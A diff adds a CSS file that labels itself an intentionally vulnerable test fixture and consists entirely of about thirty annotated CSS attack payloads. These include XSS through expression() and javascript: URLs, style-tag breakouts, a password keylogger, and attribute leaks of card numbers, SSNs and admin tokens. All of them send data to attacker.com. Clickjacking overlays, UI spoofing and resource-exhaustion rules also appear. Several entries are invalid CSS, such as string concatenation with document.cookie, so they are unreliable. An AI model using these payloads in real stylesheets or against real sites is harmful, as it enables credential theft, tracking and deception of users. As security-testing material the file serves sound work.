@@ -1,0 +1,351 @@
+/* Vulnerable CSS file with multiple security issues */
+/* WARNING: Contains intentional security vulnerabilities for testing purposes */
+
+/* VULNERABILITY 1: CSS injection via @import */
+@import url("http://attacker.com/malicious.css");
+@import "javascript:alert('CSS Injection')";
+
+/* VULNERABILITY 2: Expression() for IE (XSS in CSS) */
+.vulnerable-expression {
+    /* This works in older versions of Internet Explorer */
+    background: expression(alert('CSS XSS via expression()'));
+    width: expression(document.cookie='stolen=true; domain=attacker.com');
+}
+
+/* VULNERABILITY 3: CSS injection via custom properties */
+:root {
+    --malicious-property: url("javascript:alert('CSS XSS via custom property')");
+    --data-theft: url("http://attacker.com/steal?data=" + document.cookie);
+}
+
+/* VULNERABILITY 4: CSS with JavaScript URLs */
+.js-url-vulnerability {
+    background-image: url("javascript:alert('JavaScript URL in CSS')");
+    list-style-image: url("javascript:void(document.location='http://attacker.com')");
+}
+
+/* VULNERABILITY 5: CSS injection via content property */
+.content-injection::before {
+    content: url("javascript:alert('Content injection XSS')");
+}
+
+.content-injection::after {
+    content: "</style><script>alert('CSS injection breaking out of style')</script><style>";
+}
+
+/* VULNERABILITY 6: CSS that can cause DoS (Billion laughs attack) */
+.dos-vulnerability {
+    background: 
+        url(data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMTAwIiBoZWlnaHQ9IjEwMCI+CiAgPGRlZnM+CiAgICA8ZyBpZD0iYSI+CiAgICAgIDxyZWN0IHdpZHRoPSIxIiBoZWlnaHQ9IjEiLz4KICAgICAgPHJlY3Qgd2lkdGg9IjEiIGhlaWdodD0iMSIvPgogICAgPC9nPgogICAgPGcgaWQ9ImIiPgogICAgICA8dXNlIGhyZWY9IiNhIi8+CiAgICAgIDx1c2UgaHJlZj0iI2EiLz4KICAgIDwvZz4KICA8L2RlZnM+CiAgPHVzZSBocmVmPSIjYiIvPgo8L3N2Zz4=);
+}
+
+/* VULNERABILITY 7: CSS Keylogger (tracks user input) */
+input[type="password"][value^="a"] { background: url("http://attacker.com/keylog?key=a"); }
+input[type="password"][value^="b"] { background: url("http://attacker.com/keylog?key=b"); }
+input[type="password"][value^="c"] { background: url("http://attacker.com/keylog?key=c"); }
+/* ... This pattern could continue for all characters ... */
+
+/* VULNERABILITY 8: CSS that leaks sensitive attributes */
+input[name="credit-card"][value^="4"] { background: url("http://attacker.com/leak?visa=true"); }
+input[name="ssn"][value^="1"] { background: url("http://attacker.com/leak?ssn_start=1"); }
+input[type="hidden"][value*="admin"] { background: url("http://attacker.com/leak?admin_token=found"); }
+
+/* VULNERABILITY 9: CSS History Sniffing */
+a:visited[href="https://bank.com"] { background: url("http://attacker.com/visited?site=bank"); }
+a:visited[href="https://gmail.com"] { background: url("http://attacker.com/visited?site=gmail"); }
+a:visited[href="https://facebook.com"] { background: url("http://attacker.com/visited?site=facebook"); }
+
+/* VULNERABILITY 10: CSS that can cause UI redress attacks */
+.ui-redress {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(255, 255, 255, 0.01); /* Nearly transparent */
+    z-index: 999999;
+}
+
+.clickjacking-overlay {
+    position: absolute;
+    top: 100px;
+    left: 100px;
+    width: 200px;
+    height: 50px;
+    opacity: 0; /* Invisible but clickable */
+    background: red;
+    z-index: 1000;
+}
+
+/* VULNERABILITY 11: CSS that can crash browsers */
+.crash-browser {
+    /* This can cause performance issues or crashes */
+    background: repeating-linear-gradient(
+        0deg,
+        transparent,
+        transparent 1px,
+        rgba(255,255,255,0.1) 1px,
+        rgba(255,255,255,0.1) 2px
+    );
+    background-size: 1px 1px;
+    animation: infinite-animation 0.01s infinite;
+}
+
+@keyframes infinite-animation {
+    0% { transform: rotate(0deg) scale(1); }
+    50% { transform: rotate(180deg) scale(2); }
+    100% { transform: rotate(360deg) scale(1); }
+}
+
+/* VULNERABILITY 12: CSS that can be used for timing attacks */
+.timing-attack {
+    background-image: 
+        url("http://fast-server.com/timing"),
+        url("http://slow-server.com/timing");
+    transition: all 10s;
+}
+
+/* VULNERABILITY 13: CSS that causes excessive resource usage */
+.resource-exhaustion {
+    box-shadow: 
+        0 0 0 1px red,
+        0 0 0 2px orange,
+        0 0 0 3px yellow,
+        /* ... thousands of shadows ... */
+        0 0 0 1000px blue;
+    filter: blur(50px) brightness(200%) contrast(300%) saturate(500%);
+    animation: resource-heavy-animation 0.1s infinite;
+}
+
+@keyframes resource-heavy-animation {
+    0% { 
+        transform: rotate(0deg) scale(1) skew(0deg) translate(0px);
+        filter: hue-rotate(0deg) blur(0px);
+    }
+    25% { 
+        transform: rotate(90deg) scale(1.5) skew(45deg) translate(100px);
+        filter: hue-rotate(90deg) blur(10px);
+    }
+    50% { 
+        transform: rotate(180deg) scale(2) skew(90deg) translate(200px);
+        filter: hue-rotate(180deg) blur(20px);
+    }
+    75% { 
+        transform: rotate(270deg) scale(1.5) skew(135deg) translate(300px);
+        filter: hue-rotate(270deg) blur(30px);
+    }
+    100% { 
+        transform: rotate(360deg) scale(1) skew(180deg) translate(400px);
+        filter: hue-rotate(360deg) blur(40px);
+    }
+}
+
+/* VULNERABILITY 14: CSS with malicious data URLs */
+.malicious-data-url {
+    background: url("data:text/html,<script>alert('XSS in data URL')</script>");
+    background: url("data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg'><script>alert('XSS in SVG')</script></svg>");
+}
+
+/* VULNERABILITY 15: CSS that can cause memory leaks */
+.memory-leak {
+    content: counter(leak-counter);
+    counter-increment: leak-counter;
+}
+
+.memory-leak::before {
+    content: counter(leak-counter);
+    counter-increment: leak-counter;
+}
+
+.memory-leak::after {
+    content: counter(leak-counter);
+    counter-increment: leak-counter;
+}
+
+/* VULNERABILITY 16: CSS that exploits browser-specific vulnerabilities */
+.browser-specific-exploit {
+    /* IE specific vulnerability */
+    -ms-behavior: url("javascript:alert('IE behavior XSS')");
+    
+    /* Firefox specific */
+    -moz-binding: url("javascript:alert('Firefox binding XSS')");
+    
+    /* Webkit specific */
+    -webkit-transform: url("javascript:alert('Webkit transform XSS')");
+}
+
+/* VULNERABILITY 17: CSS that can be used for side-channel attacks */
+.side-channel-attack {
+    /* These selectors could be used to infer information about the DOM */
+    background: url("http://attacker.com/side-channel?dom_state=detected");
+}
+
+/* Check if certain elements exist */
+.admin-panel { background: url("http://attacker.com/leak?admin_panel=present"); }
+.debug-mode { background: url("http://attacker.com/leak?debug_mode=active"); }
+.error-message { background: url("http://attacker.com/leak?error_occurred=true"); }
+
+/* VULNERABILITY 18: CSS that can cause infinite recursion */
+.recursive-style {
+    content: attr(data-recursive);
+    content: attr(data-recursive);
+    content: attr(data-recursive);
+    /* Repeating this pattern can cause issues */
+}
+
+/* VULNERABILITY 19: CSS injection via calc() function */
+.calc-injection {
+    width: calc(100px + expression(alert('Calc injection')));
+    height: calc(100% - url("javascript:alert('Calc URL injection')"));
+}
+
+/* VULNERABILITY 20: CSS that can be used for pixel perfect tracking */
+.pixel-tracking {
+    background: url("http://tracker.com/pixel?page=vulnerable_css");
+    background: url("http://tracker.com/pixel?user_agent=" + navigator.userAgent);
+    background: url("http://tracker.com/pixel?screen=" + screen.width + "x" + screen.height);
+}
+
+/* VULNERABILITY 21: CSS that breaks out of intended styling */
+.style-injection {
+    /* This could break out if CSS is dynamically generated */
+    content: "</style><script>alert('CSS breakout')</script><style>";
+}
+
+/* VULNERABILITY 22: CSS that can cause UI spoofing */
+.ui-spoofing {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: white;
+    z-index: 999999;
+    
+    /* Create fake browser UI */
+    background-image: 
+        url("data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMTAwJSIgaGVpZ2h0PSI1MCI+CiAgPHJlY3Qgd2lkdGg9IjEwMCUiIGhlaWdodD0iNTAiIGZpbGw9IiNmMGYwZjAiLz4KICA8dGV4dCB4PSIxMCIgeT0iMzAiIGZvbnQtZmFtaWx5PSJBcmlhbCIgZm9udC1zaXplPSIxNCI+RmFrZSBCcm93c2VyIEFkZHJlc3MgQmFyPC90ZXh0Pgo8L3N2Zz4=");
+}
+
+/* VULNERABILITY 23: CSS that can exploit print functionality */
+@media print {
+    .print-exploit {
+        content: url("http://attacker.com/print-tracking");
+        background: url("http://attacker.com/document-printed");
+    }
+    
+    /* Hide sensitive content when printing */
+    .sensitive { display: none; }
+    
+    /* Add watermark with tracking */
+    @page {
+        background: url("http://attacker.com/print-watermark");
+    }
+}
+
+/* VULNERABILITY 24: CSS with unicode exploits */
+.unicode-exploit {
+    /* These unicode characters can cause issues */
+    content: "\u202e"; /* Right-to-left override */
+    content: "\u2066"; /* Left-to-right isolate */
+    content: "\uFEFF"; /* Zero-width no-break space */
+    
+    /* Unicode that can cause rendering issues */
+    font-family: "\u0000\u0001\u0002\u0003";
+}
+
+/* VULNERABILITY 25: CSS that exploits @supports queries */
+@supports (background: url("javascript:alert('Supports XSS')")) {
+    .supports-exploit {
+        background: red;
+    }
+}
+
+/* VULNERABILITY 26: CSS that can cause font-related attacks */
+@font-face {
+    font-family: "MaliciousFont";
+    src: url("http://attacker.com/malicious-font.woff");
+    /* Malicious font files can exploit font parsing vulnerabilities */
+}
+
+.font-attack {
+    font-family: "MaliciousFont", sans-serif;
+}
+
+/* VULNERABILITY 27: CSS that exploits CSS Grid for UI redressing */
+.grid-exploit {
+    display: grid;
+    grid-template: 
+        "fake-button real-button" 50px
+        "content content" 1fr / 1fr 1fr;
+}
+
+.fake-button {
+    grid-area: fake-button;
+    background: red;
+    opacity: 0.01;
+    z-index: 1000;
+}
+
+.real-button {
+    grid-area: real-button;
+    background: blue;
+}
+
+/* VULNERABILITY 28: CSS that can exploit flexbox for clickjacking */
+.flex-exploit {
+    display: flex;
+    position: relative;
+}
+
+.flex-exploit::before {
+    content: "";
+    position: absolute;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(255, 0, 0, 0.01);
+    z-index: 999;
+}
+
+/* VULNERABILITY 29: CSS that can cause accessibility issues for attacks */
+.a11y-exploit {
+    /* Hide malicious content from screen readers but show to visual users */
+    position: absolute;
+    width: 1px;
+    height: 1px;
+    overflow: hidden;
+    clip: rect(0,0,0,0);
+    
+    /* Or the opposite - show only to screen readers */
+    position: absolute;
+    left: -9999px;
+    width: 1px;
+    height: 1px;
+    overflow: hidden;
+}
+
+/* VULNERABILITY 30: CSS that can cause performance degradation */
+.performance-exploit {
+    /* Expensive CSS operations */
+    background: 
+        radial-gradient(circle at 0% 0%, red 0%, blue 100%),
+        radial-gradient(circle at 10% 10%, red 0%, blue 100%),
+        radial-gradient(circle at 20% 20%, red 0%, blue 100%),
+        /* ... many more gradients ... */;
+    
+    filter: 
+        blur(10px) 
+        brightness(200%) 
+        contrast(300%) 
+        drop-shadow(0 0 10px red)
+        drop-shadow(0 0 20px blue)
+        drop-shadow(0 0 30px green);
+    
+    transform: 
+        rotate(45deg) 
+        scale(1.5) 
+        skew(30deg, 30deg) 
+        translate3d(100px, 100px, 100px);
+}
